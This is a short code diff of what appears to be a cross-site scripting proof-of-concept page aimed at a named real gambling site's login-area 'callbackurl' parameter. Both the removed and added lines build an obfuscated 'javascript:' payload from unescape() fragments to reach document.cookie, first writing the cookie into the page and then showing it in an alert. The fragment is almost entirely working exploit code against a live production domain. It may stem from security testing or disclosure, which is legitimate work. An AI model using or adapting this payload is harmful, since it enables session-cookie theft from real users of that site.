@@ -18,7 +18,7 @@
 <button id="btn">TRY AGAIN (click)</button>
 <script>
 (function(){
-  var P = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
+  var P = "javascript:void(this[unescape('%61')+unescape('%6c%65%72%74')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
   var TARGET = "https://personalarea.pokerstars.es/private-area/authorize?callbackurl=" + encodeURIComponent(P);
   var NAME = "psnwin_" + Math.random().toString(36).slice(2,8);
   var logEl = document.getElementById('log');
